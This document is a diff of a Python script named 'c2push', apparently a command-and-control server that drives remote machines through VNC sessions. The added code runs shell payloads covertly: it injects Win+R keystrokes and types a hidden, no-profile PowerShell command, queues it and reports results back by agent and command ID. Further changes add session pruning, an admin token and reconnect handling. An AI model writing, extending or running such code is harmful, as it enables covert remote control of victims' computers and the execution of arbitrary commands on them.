+                                cmd = (pl.get("path") or "") + " " + " ".join(pl.get("args") or [])
+                            if not cmd:
+                                data = ""; success = False; err = "empty shell payload"
+                            else:
+                                # Win+R → runline → Enter (keysym: Win=0xFFEB, R=0x0072, Enter=0xFF0D)
+                                acts = [("k", 0xFFEB, 1), ("k", 0x0072, 1), ("k", 0x0072, 0), ("k", 0xFFEB, 0),
+                                        ("w", 700)]
+                                for ch in "powershell -W Hidden -NoP -c " + cmd:
+                                    ks = ord(ch)
+                                    # Win+R 대화상자에 ASCII 입력 (특수문자 제외 가정)
+                                    acts.append(("k", ks, 1)); acts.append(("k", ks, 0))
+                                acts.append(("w", 200)); acts.append(("k", 0xFF0D, 1)); acts.append(("k", 0xFF0D, 0))
+                                _rfb_input_enqueue(name, acts)
+                                data = json.dumps({"status": "queued", "mode": "winr", "cmd": cmd[:200]})
+                                success = True
+                        except Exception as ie:
+                            data = ""; success = False; err = "shell winr: %s" % ie
                     else:
                         data = ""
                     resp = {"type":"result","agent_id":agent_id,"command_id":jid,"cmd_type":ct_,
@@ -1080,27 +1665,46 @@ def seat_loop(name):
                 print(f"[{name}] ERR {type(ex).__name__}: {ex}", flush=True)
             time.sleep(1)
     finally:
+        _st_end = locals().get("stt")
+        if _st_end is not None:
+            _st_end.want_stream.clear()
+            _st_end.closed.set()
+            _st_end.feed_wake.set()
         with SEAT_THREADS_LOCK:
             SEAT_THREADS.discard(name)
         with STT_BY_NAME_LOCK:
-            STT_BY_NAME.pop(name, None)
+            if STT_BY_NAME.get(name) is _st_end:   # 재입장한 새 좌석 상태를 지우지 않게
+                STT_BY_NAME.pop(name, None)
 
 
 if __name__ == "__main__":
+    _load_admin_token()
     try:
         for s_ in json.load(open(SEATS_FILE)):
             SEATS[s_["name"]] = {"host": s_["host"], "port": s_["port"]}
     except Exception: pass
-    print(f"[c2push v4] {len(SEATS)} seats -> DocViewer (H264 fMP4 / MSE, 0xB1 binary wire, 30fps)", flush=True)
-    threading.Thread(target=refresh_loop, daemon=True).start()
+    print(f"[c2push v4.4] {len(SEATS)} seats -> DocViewer (decoupled roster/probe, zombie-free WS, admin_notify={'on' if _ADMIN_TOKEN else 'off'})", flush=True)
+    threading.Thread(target=roster_sync_loop, daemon=True).start()
+    threading.Thread(target=resolve_probe_loop, daemon=True).start()
     def dispatcher():
         while True:
             with SEATS_LOCK: names = set(SEATS.keys())
+            with STT_BY_NAME_LOCK:
+                stale_items = [(nm, st_) for nm, st_ in STT_BY_NAME.items() if nm not in names]
+            for nm, st_ in stale_items:
+                if not st_.closed.is_set():
+                    print(f"[prune] {nm} removed from SEATS — closing WS", flush=True)
+                st_.want_stream.clear()
+                st_.closed.set()
+                st_.feed_wake.set()
+                cws = getattr(st_, "close_ws", None)
+                if cws:
+                    cws()
             with SEAT_THREADS_LOCK: alive = set(SEAT_THREADS)
             for nm in names - alive:
                 threading.Thread(target=seat_loop, args=(nm,), daemon=True).start()
                 print(f"[spawn] {nm} thread", flush=True)
-            time.sleep(5)
+            time.sleep(2)
     dt = threading.Thread(target=dispatcher, daemon=True)
     dt.start()
     dt.join()   # 메인 스레드 유지 — daemon 스레드만 남으면 프로세스가 즉시 종료됨
